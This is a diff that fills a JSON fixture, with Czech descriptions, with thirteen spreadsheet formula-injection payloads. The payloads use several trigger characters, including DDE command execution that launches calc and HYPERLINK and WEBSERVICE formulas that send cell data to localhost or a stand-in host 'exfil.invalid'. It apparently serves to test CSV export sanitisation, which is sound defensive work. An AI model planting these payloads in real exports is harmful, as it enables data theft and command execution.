@@ -1,26 +1,15 @@
 [
-    {
-        "id": "P001",
-        "payload": "TODO",
-        "category": "formula_eval",
-        "description": "TODO"
-    },
-    {
-        "id": "P002",
-        "payload": "TODO",
-        "category": "external_request",
-        "description": "TODO"
-    },
-    {
-        "id": "P003",
-        "payload": "TODO",
-        "category": "link_exfiltration",
-        "description": "TODO"
-    },
-    {
-        "id": "P004",
-        "payload": "TODO",
-        "category": "dde",
-        "description": "TODO"
-    }
+ {"id":"P001","payload":"=1+1","trigger":"=","category":"formula_eval","description":"Základní důkaz vyhodnocení vzorce"},
+ {"id":"P002","payload":"+1+1","trigger":"+","category":"formula_eval","description":"Vzorec spuštěný znakem plus"},
+ {"id":"P003","payload":"-1+1","trigger":"-","category":"formula_eval","description":"Vzorec spuštěný znakem minus"},
+ {"id":"P004","payload":"@SUM(1,1)","trigger":"@","category":"formula_eval","description":"Vzorec spuštěný zavináčem"},
+ {"id":"P005","payload":"\t=1+1","trigger":"tab","category":"formula_eval","description":"Úvodní tabulátor obchází kontrolu prvního znaku"},
+ {"id":"P006","payload":"\r=1+1","trigger":"cr","category":"formula_eval","description":"Úvodní CR obchází kontrolu prvního znaku"},
+ {"id":"P007","payload":" =1+1","trigger":"space","category":"formula_eval","description":"Úvodní mezera, kontrolní případ (očekáván text)"},
+ {"id":"P008","payload":"=HYPERLINK(\"http://127.0.0.1:8000/?d=\"&B2,\"Detail\")","trigger":"=","category":"link_exfiltration","description":"Odkaz s daty ze sousední buňky v URL"},
+ {"id":"P009","payload":"+HYPERLINK(\"http://exfil.invalid/?d=\"&C2,\"Detail\")","trigger":"+","category":"link_exfiltration","description":"Exfiltrace odkazem se spouštěčem plus"},
+ {"id":"P010","payload":"=WEBSERVICE(\"http://127.0.0.1:8000/?d=\"&B2)","trigger":"=","category":"external_request","description":"Automatický externí dotaz s daty"},
+ {"id":"P011","payload":"=cmd|' /C calc'!A0","trigger":"=","category":"dde","description":"DDE spuštění kalkulačky jako neškodný důkaz"},
+ {"id":"P012","payload":"@SUM(1+1)*cmd|' /C calc'!A0","trigger":"@","category":"dde","description":"DDE se spouštěčem zavináč"},
+ {"id":"P013","payload":"-2+3+cmd|' /C calc'!A0","trigger":"-","category":"dde","description":"DDE se spouštěčem minus"}
 ]
